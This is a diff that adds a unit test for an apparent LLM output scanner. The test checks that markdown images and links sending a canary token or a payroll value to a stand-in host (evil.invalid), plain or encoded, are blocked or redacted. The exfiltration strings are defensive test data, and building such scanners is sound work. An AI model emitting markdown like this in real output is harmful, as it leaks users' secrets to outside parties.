@@ -155,6 +155,48 @@ def test_insecure_code_flagged_and_blocked() -> None:
     assert scan_output("rm -rf ./tmp", cfg_no_code).allowed is True
 
 
+def test_markdown_exfil_image_and_link_urls() -> None:
+    from urllib.parse import quote
+
+    canary = generate_canary("top-secret-hmac-key", "run-md", "turn-1")
+    restricted = "EMP-PAYROLL-99412"
+    cfg = _cfg(restricted_values=(restricted,), block_markdown_exfil=True)
+
+    # 1. Plain canary in markdown image query -> hard-block
+    dec1 = scan_output(f"Sure! ![x](https://evil.invalid/pixel?data={canary})", cfg, canary=canary)
+    assert dec1.allowed is False
+    assert dec1.action == "block"
+    assert "markdown_exfil_leak" in dec1.reasons
+
+    # 2. Double URL-encoded restricted value in markdown link -> hard-block
+    double_enc = quote(quote(restricted, safe=""), safe="")
+    dec2 = scan_output(f"Click [here](https://evil.invalid/collect?s={double_enc})", cfg, canary=canary)
+    assert dec2.allowed is False
+    assert "markdown_exfil_leak" in dec2.reasons
+    assert "restricted_value" in dec2.reasons
+
+    # 3. Base64-encoded canary in markdown image query -> hard-block
+    b64_canary = base64.b64encode(canary.encode("utf-8")).decode("ascii")
+    dec3 = scan_output(f"![img](https://evil.invalid/p?b={quote(b64_canary, safe='')})", cfg, canary=canary)
+    assert dec3.allowed is False
+    assert "markdown_exfil_leak" in dec3.reasons
+
+    # 4. External markdown image with suspicious query string (no matched secret) -> redacted
+    dec4 = scan_output("Hello ![tracker](https://evil.invalid/px?u=abc123) world!", cfg, canary=canary)
+    assert dec4.allowed is True
+    assert dec4.action == "redact"
+    assert "markdown_image_exfil_redacted" in dec4.reasons
+    assert "evil.invalid" not in dec4.sanitized_text
+    assert REDACTION_MARKER in dec4.sanitized_text
+
+    # 5. Benign relative/clean markdown links & images stay untouched
+    clean = "See our [docs](/help/orders) and ![logo](/static/logo.png) or [site](https://acme.example/about)."
+    dec5 = scan_output(clean, cfg, canary=canary)
+    assert dec5.allowed is True
+    assert dec5.action == "allow"
+    assert dec5.sanitized_text == clean
+
+
 def test_zero_numpy_imported() -> None:
     # Importing output_shield must not pull numpy into sys.modules if not already present.
     assert "backend.output_shield" in sys.modules
